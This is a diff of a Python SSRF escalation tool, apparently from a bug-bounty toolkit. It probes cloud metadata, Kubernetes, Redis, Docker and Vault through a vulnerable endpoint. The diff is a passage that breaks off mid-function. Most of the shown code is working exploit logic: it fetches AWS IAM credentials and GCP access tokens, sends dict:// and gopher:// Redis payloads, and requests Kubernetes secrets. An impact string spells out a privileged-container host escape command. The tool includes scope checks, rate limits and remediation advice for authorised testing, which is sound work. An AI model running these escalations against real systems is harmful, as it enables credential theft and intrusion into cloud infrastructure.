@@ -16,28 +16,42 @@ Usage:
     # With confirmed finding dict:
     bbh agents/ssrf_escalation.py --program acme --finding-json '{"url": "...", "param": "url", "method": "GET"}'
 
-    # Dry run (detection only, no exploitation):
+    # Dry run (detection only, no escalation requests):
     bbh agents/ssrf_escalation.py --program acme --ssrf-url '...' --dry-run
 
     # Import as module:
     from ssrf_escalation import run_escalation
     findings = run_escalation(ssrf_finding, program="acme")
+
+A service counts as reached only when its own content comes back and the same
+request for a dead address does not bring it. The app's normal answer, whatever
+its status code, proves nothing. Exit: 0 every probe got an answer, 3 some did
+not, 1 nothing was measured, 2 usage or scope.
 """
 
 from __future__ import annotations
 
 import argparse
+import html
 import json
 import math
+import re
 import sys
 import time
 from dataclasses import dataclass, field
-from datetime import datetime, date
+from datetime import datetime
 from pathlib import Path
 
-from typing import Optional
+from typing import Iterator, Optional
 
 import httpx
+
+try:
+    from agents.rate_limiter import create_http_limiter, host_from_url
+    from agents.scope_validator import OutOfScopeError, ScopeValidator
+except ModuleNotFoundError:  # run with agents/ itself on the path
+    from rate_limiter import create_http_limiter, host_from_url
+    from scope_validator import OutOfScopeError, ScopeValidator
 
 # ── Logger ────────────────────────────────────────────────────────────────────
 try:
@@ -96,6 +110,12 @@ class EscalationPath:
     def failed(self, label: str, exc: Exception) -> None:
         self.errors.append(f"{label}: {type(exc).__name__}")
 
+    def confirm(self, **result: str) -> None:
+        self.success = True
+        for name, value in result.items():
+            setattr(self, name, value)
+        self.escalation_steps.append(f"CONFIRMED: {self.evidence}")
+
     def missed(self, conclusion: str) -> None:
         """Record a negative result, saying how much of it was really measured."""
         if self.errors:
@@ -120,44 +140,144 @@ class EscalationResult:
     program: str
     timestamp: str
     environment_detected: list[str]
+    environment: dict[str, str]  # what each target's answer was, detected or not
     paths_attempted: list[EscalationPath]
     confirmed_escalations: list[EscalationPath]
     output_file: str = ""
 
 
 # =============================================================================
+# What a service's own answer looks like, and what a dead address gets
+# =============================================================================
+
+# Each service has one or more sets of patterns; a set matches when all of it is there.
+SIGNATURES: dict[str, list[tuple[str, ...]]] = {
+    "aws_metadata": [(r"\bami-launch-index\b", r"\binstance-id\b")],
+    "aws_credentials": [("AccessKeyId", "SecretAccessKey")],
+    "gcp_metadata": [(r"\binstance/\s+(?:\S+/\s+)*project/",)],
+    "gcp_token": [('"access_token"', '"token_type"')],
+    "azure_metadata": [('"azEnvironment"', '"vmId"')],
+    "kubernetes_api": [(r'"kind"\s*:\s*"(?:Status|\w+List)"', r'"apiVersion"'), ('"gitVersion"', '"goVersion"')],
+    "kubernetes_objects": [(r'"kind"\s*:\s*"\w+List"', '"apiVersion"', '"items"')],
+    "redis": [(r"wrong number of arguments for 'get' command",), (r"-NOAUTH Authentication required",),
+              (r"-DENIED Redis is running in protected mode",), (r"\+PONG\b",), (r"\bredis_version:",)],
+    "redis_commands": [(r"\+PONG\b",), (r"\bredis_version:",)],
+    "docker_api": [('"ApiVersion"', '"MinAPIVersion"'), ('"DockerRootDir"',), ('"ImageID"', '"NetworkSettings"')],
+    "vault": [(r'"initialized"\s*:', r'"sealed"\s*:', r'"standby"\s*:')],
+    "elasticsearch": [("You Know, for Search",)],
+    "consul": [(r'"\d+\.\d+\.\d+\.\d+:8300"',)],
+}
+
+# Nothing answers on either, so what comes back is the app's own reply to a failed fetch.
+DEAD_TARGETS = ("http://127.0.0.1:1/", "http://bbh-baseline.invalid/")
+
+
+def shows(service: str, text: str) -> bool:
+    """Whether ``text`` holds the service's own content, also when the app wrapped it in JSON or HTML."""
+    text += "\n" + html.unescape(text).replace("\\n", "\n").replace('\\"', '"')
+    return any(all(re.search(pattern, text) for pattern in patterns) for patterns in SIGNATURES[service])
+
+
+class Prober:
+    """Send targets through the SSRF at the program's pace and compare the answers with a dead address."""
+
+    def __init__(self, config: SSRFEscalationConfig):
+        self.config = config
+        self.limiter = create_http_limiter(getattr(config, "program", "general"))
+        self.gap = getattr(config, "rate_limit", 0.0)
+        self.method = getattr(config, "ssrf_method", "GET").upper()
+        if self.method not in ("GET", "POST"):
+            raise ValueError(f"SSRF method {self.method!r} is not supported: use GET or POST")
+        self.errors: list[str] = []
+        self._dead: list[tuple[int, str]] | None = None
+
+    def send(self, target: str, headers: dict[str, str] | None = None) -> httpx.Response:
+        url, param = self.config.ssrf_url, self.config.ssrf_param
+        self.limiter.wait_for_host(host_from_url(url))
+        options = {"timeout": REQUEST_TIMEOUT, "follow_redirects": False, "headers": headers}
+        if self.method == "POST" and "{" + param + "}" not in url:
+            resp = httpx.post(url, data={param: target}, **options)
+        else:
+            resp = httpx.get(build_ssrf_url(url, param, target), **options)
+        self.limiter.adapt_to_response(resp)
+        time.sleep(self.gap)
+        return resp
+
+    @staticmethod
+    def _answer(resp: httpx.Response, target: str) -> tuple[int, str]:
+        """Status and body, without the target the app may have echoed."""
+        return resp.status_code, resp.text.replace(html.escape(target), "").replace(target, "")
+
+    @property
+    def dead(self) -> list[tuple[int, str]]:
+        """What the app says about an address where nothing answers. Empty when even that got no reply."""
+        if self._dead is None:
+            self._dead = []
+            for target in DEAD_TARGETS:
+                try:
+                    self._dead.append(self._answer(self.send(target), target))
+                except httpx.HTTPError as exc:
+                    self.errors.append(f"dead address {target}: {type(exc).__name__}")
+        return self._dead
+
+    def differs(self, resp: httpx.Response, target: str) -> bool:
+        return self._answer(resp, target) not in self.dead
+
+    def reached(self, service: str, text: str) -> bool:
+        return shows(service, text) and not any(shows(service, body) for _status, body in self.dead)
+
+    def answers(self, path: EscalationPath, targets: list[tuple[str, str]],
+                headers: dict[str, str] | None = None) -> Iterator[tuple[str, str]]:
+        """Yield ``(label, text)`` for each target whose answer is not what a dead address gets."""
+        if not self.dead:
+            path.errors.extend(error for error in self.errors if error not in path.errors)
+            return
+        for label, target in targets:
+            try:
+                resp = self.send(target, headers)
+            except httpx.HTTPError as exc:
+                path.failed(label, exc)
+                continue
+            path.answered += 1
+            if self.differs(resp, target):
+                path.escalation_steps.append(f"{label}: HTTP {resp.status_code}, not what a dead address gets")
+                yield label, resp.text
+
+
+# =============================================================================
 # Environment Detection
 # =============================================================================
 
-def detect_environment(ssrf_url: str, ssrf_param: str, timeout: float = REQUEST_TIMEOUT) -> list[str]:
-    """
-    Probe the SSRF endpoint to detect what internal services are reachable.
-    Returns a list of detected environment types.
-    """
-    env_targets = [
-        ("aws_metadata", "http://169.254.169.254/latest/meta-data/"),
-        ("gcp_metadata", "http://metadata.google.internal/computeMetadata/v1/"),
-        ("azure_metadata", "http://169.254.169.254/metadata/instance?api-version=2021-02-01"),
-        ("kubernetes_api", "http://kubernetes.default.svc/api/v1/namespaces"),
-        ("redis", "http://localhost:6379/"),
-        ("docker_api", "http://localhost:2375/version"),
-        ("vault", "http://localhost:8200/v1/sys/health"),
-        ("elasticsearch", "http://localhost:9200/"),
-        ("consul", "http://localhost:8500/v1/status/leader"),
-    ]
+ENVIRONMENT_TARGETS = [
+    ("aws_metadata", "http://169.254.169.254/latest/meta-data/"),
+    ("gcp_metadata", "http://metadata.google.internal/computeMetadata/v1/"),
+    ("azure_metadata", "http://169.254.169.254/metadata/instance?api-version=2021-02-01"),
+    ("kubernetes_api", "https://kubernetes.default.svc/api/v1/namespaces"),
+    ("redis", "http://localhost:6379/"),
+    ("docker_api", "http://localhost:2375/version"),
+    ("vault", "http://localhost:8200/v1/sys/health"),
+    ("elasticsearch", "http://localhost:9200/"),
+    ("consul", "http://localhost:8500/v1/status/leader"),
+]
 
-    detected = []
+DETECTED, DIFFERENT, SAME = "detected", "different from a dead address, not recognised", "same as a dead address"
 
-    for env_name, target in env_targets:
-        test_url = build_ssrf_url(ssrf_url, ssrf_param, target)
+
+def detect_environment(prober: Prober) -> dict[str, str]:
+    """Say for each internal service whether its own content came back, or what did."""
+    states = {}
+    for name, target in ENVIRONMENT_TARGETS:
+        if not prober.dead:
+            states[name] = "not measured: no answer for a dead address to compare with"
+            continue
         try:
-            resp = httpx.get(test_url, timeout=timeout, follow_redirects=False)
-            if resp.status_code < 500:
-                detected.append(env_name)
-        except (httpx.TimeoutException, httpx.ConnectError, httpx.RemoteProtocolError):
-            pass
-
-    return detected
+            resp = prober.send(target)
+        except httpx.HTTPError as exc:
+            states[name] = f"not measured: {type(exc).__name__}"
+            continue
+        states[name] = (DETECTED if prober.reached(name, resp.text)
+                        else DIFFERENT if prober.differs(resp, target) else SAME)
+    return states
 
 
 # =============================================================================
@@ -201,7 +321,7 @@ def build_ssrf_url(base_url: str, param: str, payload: str) -> str:
 # Escalation Path: AWS Metadata
 # =============================================================================
 
-def try_aws_metadata(config: SSRFEscalationConfig) -> EscalationPath:
+def try_aws_metadata(config: SSRFEscalationConfig, prober: Prober | None = None) -> EscalationPath:
     """
     Attempt AWS metadata service exploitation via SSRF.
 
@@ -211,73 +331,42 @@ def try_aws_metadata(config: SSRFEscalationConfig) -> EscalationPath:
         name="aws_metadata",
         description="AWS EC2 Instance Metadata Service exploitation via SSRF"
     )
-    path.escalation_steps.append("SSRF endpoint confirmed")
-
-    # Step 1: Try AWS metadata root
-    targets = [
+    prober = prober or Prober(config)
+    roles_url = "http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+    role = ""
+    for label, text in prober.answers(path, [
         ("meta-data/", "http://169.254.169.254/latest/meta-data/"),
-        ("meta-data/iam/security-credentials/", "http://169.254.169.254/latest/meta-data/iam/security-credentials/"),
-        ("meta-data/iam/security-credentials/", "http://169.254.169.254/latest/meta-data/iam/security-credentials/"),
+        ("meta-data/iam/security-credentials/", roles_url),
         ("user-data/", "http://169.254.169.254/latest/user-data/"),
-        ("hostname/", "http://169.254.169.254/latest/meta-data/hostname"),
-    ]
-
-    iam_role = None
-    creds_found = False
-
-    for label, target in targets:
-        test_url = build_ssrf_url(config.ssrf_url, config.ssrf_param, target)
-        try:
-            resp = httpx.get(test_url, timeout=REQUEST_TIMEOUT, follow_redirects=False)
-            path.answered += 1
-            if resp.status_code in (200, 301, 302):
-                evidence = resp.text[:300].strip()
-                path.escalation_steps.append(f"AWS metadata accessible: {label} → {resp.status_code}")
-
-                if "security-credentials" in target and resp.status_code == 200:
-                    # This should contain the IAM role name
-                    role_name = evidence.strip()
-                    path.escalation_steps.append(f"IAM role detected: {role_name}")
-                    iam_role = role_name
-
-                    # Now fetch the actual credentials
-                    cred_url = build_ssrf_url(
-                        config.ssrf_url, config.ssrf_param,
-                        f"http://169.254.169.254/latest/meta-data/iam/security-credentials/{role_name}"
-                    )
-                    try:
-                        cred_resp = httpx.get(cred_url, timeout=REQUEST_TIMEOUT)
-                        if cred_resp.status_code == 200:
-                            cred_text = cred_resp.text
-                            # Check for AWS credential markers
-                            if "AccessKeyId" in cred_text and "SecretAccessKey" in cred_text:
-                                creds_found = True
-                                path.evidence = f"AWS credentials leaked for role: {role_name}"
-                                path.escalation_steps.append(f"AWS credentials obtained for IAM role: {role_name}")
-                                break
-                    except Exception as exc:
-                        path.failed(f"credentials for {role_name}", exc)
-        except Exception as exc:
-            path.failed(label, exc)
-
-    if creds_found:
-        path.success = True
-        path.impact = (
-            f"AWS EC2 IAM role credentials leaked via SSRF. Attacker can assume this IAM role "
-            f"and perform actions authorized for the role (e.g., S3 data access, Lambda execution, "
-            f"Secrets Manager access) depending on the role's attached policies."
-        )
-        path.severity = "Critical"
-        path.cvss = "9.1 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)"
-        path.recommendation = (
-            "Block access to the EC2 metadata service (169.254.169.254) from the application process. "
-            "Use IMDSv2 which requires a session token (PUT request). "
-            "Apply VPC endpoint for EC2 metadata service to prevent subnet-level access."
-        )
-        path.escalation_steps.append("CONFIRMED: AWS credentials accessible via SSRF")
-    else:
+    ]):
+        if prober.reached("aws_metadata", text):
+            path.escalation_steps.append("The EC2 metadata listing came back")
+        # The role listing is one bare name; anything else is not one.
+        if label.endswith("security-credentials/"):
+            if re.fullmatch(r"[\w+=,.@-]{1,64}", text.strip()):
+                role = text.strip()
+            else:
+                path.escalation_steps.append(f"Not a bare role name: {text[:80]!r}. If it holds one, request {roles_url}ROLE")
+    if role:
+        for _label, text in prober.answers(path, [(f"credentials for {role}", roles_url + role)]):
+            if prober.reached("aws_credentials", text):
+                path.confirm(
+                    evidence=f"AWS credentials leaked for role: {role}",
+                    impact=(
+                        "AWS EC2 IAM role credentials leaked via SSRF. Attacker can assume this IAM role "
+                        "and perform actions authorized for the role (e.g., S3 data access, Lambda execution, "
+                        "Secrets Manager access) depending on the role's attached policies."
+                    ),
+                    severity="Critical",
+                    cvss="9.1 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)",
+                    recommendation=(
+                        "Block access to the EC2 metadata service (169.254.169.254) from the application process. "
+                        "Use IMDSv2 which requires a session token (PUT request). "
+                        "Apply VPC endpoint for EC2 metadata service to prevent subnet-level access."
+                    ),
+                )
+    if not path.success:
         path.missed("No IAM credentials in the responses")
-
     return path
 
 
@@ -285,7 +374,7 @@ def try_aws_metadata(config: SSRFEscalationConfig) -> EscalationPath:
 # Escalation Path: GCP Metadata
 # =============================================================================
 
-def try_gcp_metadata(config: SSRFEscalationConfig) -> EscalationPath:
+def try_gcp_metadata(config: SSRFEscalationConfig, prober: Prober | None = None) -> EscalationPath:
     """
     Attempt GCP Compute Engine Metadata Server exploitation via SSRF.
 
@@ -295,54 +384,33 @@ def try_gcp_metadata(config: SSRFEscalationConfig) -> EscalationPath:
         name="gcp_metadata",
         description="GCP Compute Engine Metadata Server exploitation via SSRF"
     )
-    path.escalation_steps.append("SSRF endpoint confirmed")
-
-    headers = {"Metadata-Flavor": "Google"}
-    targets = [
-        ("project/", "http://metadata.google.internal/computeMetadata/v1/project/project-id"),
-        ("instance/name", "http://metadata.google.internal/computeMetadata/v1/instance/name"),
-        ("service-accounts/", "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/"),
-        ("token", "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"),
-    ]
-
-    token_found = False
-    project_id = None
-
-    for label, target in targets:
-        test_url = build_ssrf_url(config.ssrf_url, config.ssrf_param, target)
-        try:
-            resp = httpx.get(test_url, timeout=REQUEST_TIMEOUT, headers=headers, follow_redirects=False)
-            path.answered += 1
-            if resp.status_code == 200:
-                evidence = resp.text[:300].strip()
-                path.escalation_steps.append(f"GCP metadata accessible: {label} → {resp.status_code}")
-
-                if label == "project/" and evidence:
-                    project_id = evidence
-                elif "token" in label and '"access_token"' in evidence:
-                    token_found = True
-                    path.evidence = "GCP OAuth2 access token leaked via metadata service"
-                    path.escalation_steps.append("CONFIRMED: GCP access token obtained")
-                    break
-        except Exception as exc:
-            path.failed(label, exc)
-
-    if token_found:
-        path.success = True
-        path.impact = (
-            f"GCP OAuth2 access token leaked via SSRF. Attacker can authenticate as the Compute Engine "
-            f"service account and perform actions authorized for that account in project {project_id or 'unknown'}."
-        )
-        path.severity = "Critical"
-        path.cvss = "9.1 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)"
-        path.recommendation = (
-            "Enable VPC firewall rules blocking access to the metadata server from application instances. "
-            "Use the --no-address flag on GCE instances to prevent external IP assignment. "
-            "Enable OS Login or Shielded VMs for additional hardening."
-        )
-    else:
+    prober = prober or Prober(config)
+    root = "http://metadata.google.internal/computeMetadata/v1/"
+    # The server only answers with this header, so it works only where the app passes it on.
+    for _label, text in prober.answers(path, [
+        ("project/", root + "project/project-id"),
+        ("instance/name", root + "instance/name"),
+        ("service-accounts/", root + "instance/service-accounts/"),
+        ("token", root + "instance/service-accounts/default/token"),
+    ], headers={"Metadata-Flavor": "Google"}):
+        if prober.reached("gcp_token", text):
+            path.confirm(
+                evidence="GCP OAuth2 access token leaked via metadata service",
+                impact=(
+                    "GCP OAuth2 access token leaked via SSRF. Attacker can authenticate as the Compute Engine "
+                    "service account and perform actions authorized for that account in its project."
+                ),
+                severity="Critical",
+                cvss="9.1 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)",
+                recommendation=(
+                    "Enable VPC firewall rules blocking access to the metadata server from application instances. "
+                    "Use the --no-address flag on GCE instances to prevent external IP assignment. "
+                    "Enable OS Login or Shielded VMs for additional hardening."
+                ),
+            )
+            break
+    if not path.success:
         path.missed("No access token in the responses")
-
     return path
 
 
@@ -350,62 +418,46 @@ def try_gcp_metadata(config: SSRFEscalationConfig) -> EscalationPath:
 # Escalation Path: Kubernetes
 # =============================================================================
 
-def try_k8s_escalation(config: SSRFEscalationConfig) -> EscalationPath:
+def try_k8s_escalation(config: SSRFEscalationConfig, prober: Prober | None = None) -> EscalationPath:
     """
     Attempt Kubernetes API exploitation via SSRF.
 
-    Path: SSRF → K8s API → service account token → cluster admin
+    Path: SSRF → K8s API → cluster objects without a token
     """
     path = EscalationPath(
         name="kubernetes",
         description="Kubernetes API server exploitation via SSRF"
     )
-    path.escalation_steps.append("SSRF endpoint confirmed")
-
-    targets = [
-        ("k8s_api_root", "http://kubernetes.default.svc/api/v1/namespaces"),
-        ("k8s_api_version", "http://kubernetes.default.svc/version"),
-        ("k8s_secrets", "http://10.0.0.1:10255/api/v1/secrets"),
-        ("k8s_service_account", "http://10.0.0.1:6443/api/v1/namespaces/default/serviceaccounts"),
-    ]
-
-    token_found = False
-    accessible_path = None
-
-    for label, target in targets:
-        test_url = build_ssrf_url(config.ssrf_url, config.ssrf_param, target)
-        try:
-            resp = httpx.get(test_url, timeout=REQUEST_TIMEOUT, follow_redirects=False)
-            path.answered += 1
-            if resp.status_code in (200, 201, 401, 403):
-                path.escalation_steps.append(f"K8s API accessible: {label} → {resp.status_code}")
-                if accessible_path is None:
-                    accessible_path = label
-                # 401/403 means the API is reachable but we need a token
-                if resp.status_code == 200 and ("Kind" in resp.text or "items" in resp.text):
-                    path.success = True
-                    path.evidence = f"Kubernetes API accessible at: {label}"
-                    path.impact = (
-                        "Kubernetes API reachable via SSRF without authentication. "
-                        "An attacker could list secrets, pod logs, or execute commands in pods depending on RBAC."
-                    )
-                    path.severity = "Critical"
-                    path.cvss = "9.3 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H)"
-                    path.recommendation = (
-                        "Block access to the Kubernetes API server from application pods. "
-                        "Enforce network policies to restrict pod-to-pod communication. "
-                        "Enable RBAC and follow least-privilege principles for service accounts."
-                    )
-                    path.escalation_steps.append("CONFIRMED: K8s API accessible")
-                    break
-        except Exception as exc:
-            path.failed(label, exc)
-
+    prober = prober or Prober(config)
+    reached = ""
+    for label, text in prober.answers(path, [
+        ("k8s_namespaces", "https://kubernetes.default.svc/api/v1/namespaces"),
+        ("k8s_version", "https://kubernetes.default.svc/version"),
+        ("k8s_secrets", "https://kubernetes.default.svc/api/v1/secrets"),
+        ("k8s_kubelet_pods", "http://10.0.0.1:10255/pods"),
+    ]):
+        if prober.reached("kubernetes_objects", text):
+            path.confirm(
+                evidence=f"Kubernetes objects returned by: {label}",
+                impact=(
+                    "Kubernetes API reachable via SSRF without authentication. "
+                    "An attacker could list secrets, pod logs, or execute commands in pods depending on RBAC."
+                ),
+                severity="Critical",
+                cvss="9.3 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H)",
+                recommendation=(
+                    "Block access to the Kubernetes API server from application pods. "
+                    "Enforce network policies to restrict pod-to-pod communication. "
+                    "Enable RBAC and follow least-privilege principles for service accounts."
+                ),
+            )
+            break
+        if prober.reached("kubernetes_api", text):
+            reached = reached or label
     if not path.success:
-        path.missed("K8s API not accessible or returned unexpected response")
-        if accessible_path:
-            path.escalation_steps.append(f"API was reachable at: {accessible_path} but returned no data")
-
+        path.missed("No Kubernetes objects in the responses")
+        if reached:
+            path.escalation_steps.append(f"The API itself answered at {reached} (version or access refusal), no objects")
     return path
 
 
@@ -413,79 +465,48 @@ def try_k8s_escalation(config: SSRFEscalationConfig) -> EscalationPath:
 # Escalation Path: Redis
 # =============================================================================
 
-def try_redis_escalation(config: SSRFEscalationConfig) -> EscalationPath:
+def try_redis_escalation(config: SSRFEscalationConfig, prober: Prober | None = None) -> EscalationPath:
     """
     Attempt Redis exploitation via SSRF.
 
-    Path: SSRF → Redis → read sensitive data / enumerate keys
+    Path: SSRF → Redis → run commands without a password
 
-    NOTE: We do NOT write cron jobs or SSH keys. We confirm reachability
-    and report the ability to read Redis data.
+    NOTE: We do NOT write cron jobs or SSH keys, and read no keys. PING and INFO
+    show whether commands run.
     """
     path = EscalationPath(
         name="redis",
         description="Redis server exploitation via SSRF (read/enumeration)"
     )
-    path.escalation_steps.append("SSRF endpoint confirmed")
-
-    # Try Redis INFO command via dict:// protocol (some Python http libs support this)
-    # Or via HTTP if Redis has a web interface
-    targets = [
-        ("redis_info", "http://localhost:6379/"),
-        ("redis_ping", "http://localhost:6379/PING"),
-        ("redis_keys", "http://localhost:6379/KEYS%20*"),
-    ]
-
-    redis_reachable = False
-
-    for label, target in targets:
-        test_url = build_ssrf_url(config.ssrf_url, config.ssrf_param, target)
-        try:
-            resp = httpx.get(test_url, timeout=REQUEST_TIMEOUT, follow_redirects=False)
-            path.answered += 1
-            # Redis returns non-HTTP responses, but httpx may parse them oddly
-            if resp.status_code < 500:
-                path.escalation_steps.append(f"Redis appears accessible: {label} → HTTP {resp.status_code}")
-                redis_reachable = True
-                break
-        except Exception as exc:
-            path.failed(label, exc)
-
-    # Try Gopher-based exploitation (commonly used for Redis via SSRF)
-    if not redis_reachable:
-        gopher_payload = "PING\r\n"
-        encoded = "".join(f"%{ord(c):02X}" for c in gopher_payload)
-        test_url = build_ssrf_url(
-            config.ssrf_url, config.ssrf_param,
-            f"http://localhost:6379/{encoded}"
-        )
-        try:
-            resp = httpx.get(test_url, timeout=REQUEST_TIMEOUT)
-            path.answered += 1
-            path.escalation_steps.append(f"Redis gopher probe: HTTP {resp.status_code}")
-            if resp.status_code < 500:
-                redis_reachable = True
-        except Exception as exc:
-            path.failed("redis_gopher", exc)
-
-    if redis_reachable:
-        path.success = True
-        path.evidence = "Redis server accessible via SSRF (unauthenticated or weak auth)"
-        path.impact = (
-            "Redis is reachable via SSRF without authentication. An attacker can read any data stored in "
-            "Redis, including session tokens, cached API keys, or application secrets. If Redis runs as root, "
-            "CONFIG rewrite attacks could overwrite startup scripts for persistent RCE."
-        )
-        path.severity = "High"
-        path.cvss = "8.6 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N)"
-        path.recommendation = (
-            "Bind Redis to localhost only (127.0.0.1). Enable Redis AUTH. "
-            "Do not expose Redis port externally. Use network ACLs/firewall rules."
-        )
-        path.escalation_steps.append("CONFIRMED: Redis accessible via SSRF")
-    else:
-        path.missed("Redis not accessible via SSRF")
-
+    prober = prober or Prober(config)
+    reached = ""
+    for label, text in prober.answers(path, [
+        ("redis_http", "http://localhost:6379/"),
+        ("redis_dict_info", "dict://localhost:6379/INFO"),
+        ("redis_gopher_ping", "gopher://localhost:6379/_PING%0D%0A"),
+    ]):
+        if prober.reached("redis_commands", text):
+            path.confirm(
+                evidence=f"Redis ran a command without a password: {label}",
+                impact=(
+                    "Redis is reachable via SSRF without authentication. An attacker can read any data stored in "
+                    "Redis, including session tokens, cached API keys, or application secrets. If Redis runs as root, "
+                    "CONFIG rewrite attacks could overwrite startup scripts for persistent RCE."
+                ),
+                severity="High",
+                cvss="8.6 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:N)",
+                recommendation=(
+                    "Bind Redis to localhost only (127.0.0.1). Enable Redis AUTH. "
+                    "Do not expose Redis port externally. Use network ACLs/firewall rules."
+                ),
+            )
+            break
+        if prober.reached("redis", text):
+            reached = reached or label
+    if not path.success:
+        path.missed("No Redis command ran")
+        if reached:
+            path.escalation_steps.append(f"Redis itself answered at {reached} with an error, so it is reachable")
     return path
 
 
@@ -493,7 +514,7 @@ def try_redis_escalation(config: SSRFEscalationConfig) -> EscalationPath:
 # Escalation Path: Docker
 # =============================================================================
 
-def try_docker_escalation(config: SSRFEscalationConfig) -> EscalationPath:
+def try_docker_escalation(config: SSRFEscalationConfig, prober: Prober | None = None) -> EscalationPath:
     """
     Attempt Docker Daemon exploitation via SSRF.
 
@@ -503,55 +524,31 @@ def try_docker_escalation(config: SSRFEscalationConfig) -> EscalationPath:
         name="docker",
         description="Docker Daemon API exploitation via SSRF"
     )
-    path.escalation_steps.append("SSRF endpoint confirmed")
-
-    targets = [
+    prober = prober or Prober(config)
+    for label, text in prober.answers(path, [
         ("docker_version", "http://localhost:2375/version"),
         ("docker_info", "http://localhost:2375/info"),
         ("docker_containers", "http://localhost:2375/v1.41/containers/json"),
-    ]
-
-    docker_reachable = False
-    docker_version = None
-
-    for label, target in targets:
-        test_url = build_ssrf_url(config.ssrf_url, config.ssrf_param, target)
-        try:
-            resp = httpx.get(test_url, timeout=REQUEST_TIMEOUT, follow_redirects=False)
-            path.answered += 1
-            if resp.status_code == 200:
-                docker_reachable = True
-                path.escalation_steps.append(f"Docker API accessible: {label} → {resp.status_code}")
-                if "Version" in resp.text:
-                    try:
-                        import json as _json
-                        data = _json.loads(resp.text)
-                        docker_version = data.get("Version", "unknown")
-                    except ValueError:
-                        pass  # not JSON: the version stays unknown
-                break
-        except Exception as exc:
-            path.failed(label, exc)
-
-    if docker_reachable:
-        path.success = True
-        path.evidence = f"Docker Daemon API accessible via SSRF (version: {docker_version or 'unknown'})"
-        path.impact = (
-            "Docker Daemon exposed via SSRF allows an attacker to create a privileged container, "
-            "mount the host filesystem, and escape to host root. Attack: "
-            "docker run -v /:/host --privileged alpine chroot /host"
-        )
-        path.severity = "Critical"
-        path.cvss = "10.0 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H)"
-        path.recommendation = (
-            "Do not expose the Docker daemon socket to application containers. "
-            "Use rootless Docker mode. Apply seccomp and AppArmor/SELinux profiles. "
-            "If Docker API must be exposed, use TLS mutual authentication."
-        )
-        path.escalation_steps.append("CONFIRMED: Docker API accessible → potential container escape to host root")
-    else:
-        path.missed("Docker API not accessible via SSRF")
-
+    ]):
+        if prober.reached("docker_api", text):
+            path.confirm(
+                evidence=f"Docker Daemon API answered without authentication: {label}",
+                impact=(
+                    "The Docker daemon answers without authentication. If the SSRF can also send POST with a body, "
+                    "an attacker can create a privileged container, mount the host filesystem, and escape to host root: "
+                    "docker run -v /:/host --privileged alpine chroot /host"
+                ),
+                severity="Critical",
+                cvss="10.0 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H)",
+                recommendation=(
+                    "Do not expose the Docker daemon socket to application containers. "
+                    "Use rootless Docker mode. Apply seccomp and AppArmor/SELinux profiles. "
+                    "If Docker API must be exposed, use TLS mutual authentication."
+                ),
+            )
+            break
+    if not path.success:
+        path.missed("No Docker API content in the responses")
     return path
 
 
@@ -559,59 +556,35 @@ def try_docker_escalation(config: SSRFEscalationConfig) -> EscalationPath:
 # Escalation Path: Vault
 # =============================================================================
 
-def try_vault_escalation(config: SSRFEscalationConfig) -> EscalationPath:
+def try_vault_escalation(config: SSRFEscalationConfig, prober: Prober | None = None) -> EscalationPath:
     """
-    Attempt HashiCorp Vault exploitation via SSRF.
+    Check whether HashiCorp Vault is reachable via SSRF.
 
-    Path: SSRF → Vault API → read secrets → cross-system access
+    Path: SSRF → Vault API. Its health page needs no token, so this shows reach, not secrets.
     """
     path = EscalationPath(
         name="vault",
-        description="HashiCorp Vault exploitation via SSRF"
+        description="HashiCorp Vault reachable via SSRF"
     )
-    path.escalation_steps.append("SSRF endpoint confirmed")
-
-    targets = [
-        ("vault_health", "http://localhost:8200/v1/sys/health"),
-        ("vault_secrets", "http://localhost:8200/v1/sys/secrets"),
-        ("vault_keys", "http://localhost:8200/v1/sys/key-status"),
-    ]
-
-    vault_reachable = False
-
-    for label, target in targets:
-        test_url = build_ssrf_url(config.ssrf_url, config.ssrf_param, target)
-        try:
-            resp = httpx.get(test_url, timeout=REQUEST_TIMEOUT, follow_redirects=False)
-            path.answered += 1
-            if resp.status_code in (200, 201, 429):
-                vault_reachable = True
-                path.escalation_steps.append(f"Vault API accessible: {label} → {resp.status_code}")
-                if resp.status_code == 429:
-                    path.escalation_steps.append("Vault is sealed (needs unseal) — API still reachable")
-                break
-        except Exception as exc:
-            path.failed(label, exc)
-
-    if vault_reachable:
-        path.success = True
-        path.evidence = "HashiCorp Vault API accessible via SSRF"
-        path.impact = (
-            "Vault API reachable via SSRF. Depending on authentication status and policies, "
-            "an attacker could read secrets, API keys, database credentials, or PGP keys stored in Vault. "
-            "If unauthenticated or with weak policies, full secret exfiltration is possible."
-        )
-        path.severity = "Critical"
-        path.cvss = "9.1 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H)"
-        path.recommendation = (
-            "Vault should not be reachable from application-side SSRF. "
-            "Use network policies to restrict access. Enable Vault's native IP restrictions. "
-            "Ensure Vault is deployed with strong authentication (Kubernetes SA, AppRole, etc.)."
-        )
-        path.escalation_steps.append("CONFIRMED: Vault API accessible")
-    else:
-        path.missed("Vault API not accessible via SSRF")
-
+    prober = prober or Prober(config)
+    for label, text in prober.answers(path, [("vault_health", "http://localhost:8200/v1/sys/health")]):
+        if prober.reached("vault", text):
+            path.confirm(
+                evidence=f"HashiCorp Vault answered via SSRF: {label}",
+                impact=(
+                    "Vault's own health reply came back, so the app can reach it. No secret was read: "
+                    "that needs a token or a policy that allows reads without one."
+                ),
+                severity="Medium",
+                cvss="5.8 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:N/A:N)",
+                recommendation=(
